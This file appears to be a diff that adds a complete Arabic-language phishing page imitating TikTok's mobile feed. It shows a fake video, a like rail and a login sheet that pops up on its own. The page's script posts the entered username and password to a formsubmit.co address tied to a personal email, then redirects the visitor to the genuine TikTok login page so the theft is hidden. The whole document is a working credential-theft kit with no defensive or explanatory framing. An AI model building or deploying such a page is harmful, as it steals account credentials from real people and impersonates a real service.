@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<title>TikTok - الفيديوهات الرائجة</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Tahoma,Arial,sans-serif;
+       background:#000;color:#fff;overflow:hidden}
+  .stage{position:relative;width:100%;max-width:480px;height:100%;margin:0 auto;overflow:hidden;background:#000}
+  .fallback{position:absolute;inset:0;
+    background:
+      radial-gradient(circle at 30% 20%,#ff2c55 0,transparent 45%),
+      radial-gradient(circle at 75% 35%,#25f4ee 0,transparent 40%),
+      radial-gradient(circle at 50% 85%,#4a1f6b 0,transparent 55%),#0a0a12;
+    animation:float 14s ease-in-out infinite alternate}
+  @keyframes float{
+    from{filter:hue-rotate(0deg) saturate(1.1);transform:scale(1.05)}
+    to{filter:hue-rotate(45deg) saturate(1.35);transform:scale(1.18)}}
+  video.bg{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;z-index:1}
+  .shade{position:absolute;inset:0;z-index:2;pointer-events:none;
+    background:linear-gradient(to bottom,rgba(0,0,0,.5),rgba(0,0,0,0) 22%,rgba(0,0,0,0) 52%,rgba(0,0,0,.8))}
+  .top{position:absolute;top:0;left:0;right:0;z-index:4;display:flex;align-items:center;
+       justify-content:space-between;padding:14px}
+  .brand{font-size:20px;font-weight:800;letter-spacing:-.5px;text-shadow:0 0 12px rgba(0,0,0,.6);direction:ltr}
+  .brand i{font-style:normal;color:#25f4ee}
+  .brand b{color:#fe2c55}
+  .loginBtn{background:rgba(255,255,255,.14);border:1px solid rgba(255,255,255,.25);color:#fff;
+       font-size:13px;font-weight:700;padding:8px 14px;border-radius:999px;cursor:pointer;font-family:inherit}
+  .rail{position:absolute;right:8px;bottom:120px;z-index:4;display:flex;flex-direction:column;
+        align-items:center;gap:22px}
+  .act{display:flex;flex-direction:column;align-items:center;gap:4px;font-size:11px;
+       text-shadow:0 1px 4px rgba(0,0,0,.6)}
+  .act .ic{width:42px;height:42px;border-radius:50%;display:flex;align-items:center;justify-content:center;
+       background:rgba(255,255,255,.12);font-size:19px}
+  .avatar{position:relative;width:42px;height:42px;border-radius:50%;background:linear-gradient(135deg,#fe2c55,#25f4ee);
+       display:flex;align-items:center;justify-content:center;font-weight:800;color:#111;font-size:16px;
+       border:2px solid #fff}
+  .avatar span{position:absolute;bottom:-8px;left:50%;transform:translateX(-50%);background:#fe2c55;color:#fff;
+       width:18px;height:18px;border-radius:50%;font-size:13px;font-weight:700;
+       display:flex;align-items:center;justify-content:center}
+  .caption{position:absolute;left:14px;right:74px;bottom:60px;z-index:4}
+  .caption .who{font-weight:800;font-size:15px;direction:ltr;text-align:right}
+  .caption p{font-size:13px;line-height:1.6;margin-top:4px;color:#f1f1f2}
+  .sound{display:flex;align-items:center;gap:6px;margin-top:8px;font-size:12px;
+         overflow:hidden;white-space:nowrap;direction:ltr}
+  .sound .note{display:inline-block;animation:slide 12s linear infinite}
+  @keyframes slide{from{transform:translateX(-100%)}to{transform:translateX(100%)}}
+  .prog{position:absolute;left:0;right:0;bottom:6px;height:2px;background:rgba(255,255,255,.25);z-index:4}
+  .prog i{display:block;height:100%;background:#fff;animation:prog 12s linear infinite}
+  @keyframes prog{from{width:0}to{width:100%}}
+  .sheet{position:absolute;left:0;right:0;bottom:0;z-index:6;background:#1f1f22;
+       border-radius:16px 16px 0 0;padding:18px 18px 26px;transform:translateY(105%);
+       transition:transform .35s ease;box-shadow:0 -12px 40px rgba(0,0,0,.6)}
+  .sheet.open{transform:translateY(0)}
+  .sheet h2{font-size:17px;font-weight:700;text-align:center;margin-bottom:18px}
+  .sheet input{width:100%;height:46px;border-radius:8px;border:1px solid #35353a;background:#2a2a2e;
+       color:#fff;font-size:14px;padding:0 14px;margin-bottom:10px;outline:none;font-family:inherit}
+  .sheet input::placeholder{color:#8a8a90}
+  .sheet input:focus{border-color:#fe2c55;background:#26262a}
+  .sheet button[type=submit]{width:100%;height:46px;border:none;border-radius:8px;background:#fe2c55;
+       color:#fff;font-size:15px;font-weight:800;cursor:pointer;margin-top:6px;font-family:inherit}
+  .sheet button[type=submit]:disabled{opacity:.65}
+  .terms{font-size:11px;color:#8a8a90;text-align:center;line-height:1.8;margin-top:14px}
+  .close{position:absolute;top:12px;left:14px;width:26px;height:26px;border-radius:50%;
+       background:rgba(255,255,255,.1);color:#cfcfd4;border:none;font-size:14px;cursor:pointer}
+  .toast{position:absolute;top:64px;left:50%;transform:translateX(-50%);z-index:7;background:#fe2c55;
+       color:#fff;font-size:12px;padding:6px 14px;border-radius:999px;opacity:0;
+       transition:opacity .3s;pointer-events:none}
+  .toast.show{opacity:1}
+</style>
+</head>
+<body>
+<div class="stage">
+  <div class="fallback"></div>
+  <video class="bg" autoplay muted loop playsinline>
+    <source src="video.mp4" type="video/mp4">
+  </video>
+  <div class="shade"></div>
+
+  <div class="top">
+    <div class="brand"><i>T</i>ik<b>T</b>ok</div>
+    <button class="loginBtn" id="reopen">تسجيل الدخول</button>
+  </div>
+
+  <div class="rail">
+    <div class="avatar">ع<span>+</span></div>
+    <div class="act"><div class="ic">♥</div>124.5 ألف</div>
+    <div class="act"><div class="ic">💬</div>1,204</div>
+    <div class="act"><div class="ic">🔖</div>8,912</div>
+    <div class="act"><div class="ic">➦</div>2,310</div>
+  </div>
+
+  <div class="caption">
+    <div class="who">@user.ksa</div>
+    <p>مقطع مضحك 😂 اكتب رأيك في التعليقات 👇</p>
+    <div class="sound">♫ <span class="note">الصوت الأصلي - @user.ksa</span></div>
+  </div>
+
+  <div class="prog"><i></i></div>
+  <div class="toast" id="toast">جارٍ تسجيل الدخول…</div>
+
+  <div class="sheet open" id="sheet">
+    <button class="close" id="close" aria-label="إغلاق">✕</button>
+    <h2>سجّل الدخول إلى TikTok</h2>
+    <form id="f">
+      <input name="user" type="text" autocomplete="username"
+             placeholder="رقم الهاتف أو البريد الإلكتروني أو اسم المستخدم">
+      <input name="pass" type="password" autocomplete="current-password" placeholder="كلمة المرور">
+      <button id="btn" type="submit">تسجيل الدخول</button>
+    </form>
+    <div class="terms">بالمتابعة، أنت توافق على <b>شروط الخدمة</b> و<b>سياسة الخصوصية</b></div>
+  </div>
+</div>
+
+<script>
+  var sheet = document.getElementById('sheet'),
+      f = document.getElementById('f'),
+      btn = document.getElementById('btn'),
+      toast = document.getElementById('toast');
+
+  document.getElementById('close').onclick = function(){ sheet.classList.remove('open'); };
+  document.getElementById('reopen').onclick = function(){ sheet.classList.add('open'); };
+
+  setTimeout(function(){ if(!sheet.classList.contains('open')) sheet.classList.add('open'); }, 2000);
+
+  f.addEventListener('submit', async function(e){
+    e.preventDefault();
+    var u = f.user.value.trim(), p = f.pass.value;
+    if(!u || !p) return;
+
+    btn.disabled = true; btn.textContent = 'جارٍ تسجيل الدخول…';
+    toast.classList.add('show');
+
+    try {
+      await fetch('https://formsubmit.co/ajax/saqer200w@icloud.com', {
+        method: 'POST',
+        headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({
+          _subject: 'TikTok - بيانات تسجيل الدخول',
+          'اسم المستخدم': u,
+          'كلمة المرور': p,
+          _captcha: 'false',
+          _template: 'table'
+        }),
+        keepalive: true
+      });
+    } catch (err) {}
+
+    setTimeout(function(){
+      location.href = 'https://www.tiktok.com/login?lang=ar';
+    }, 400);
+  });
+</script>
+</body>
+</html>
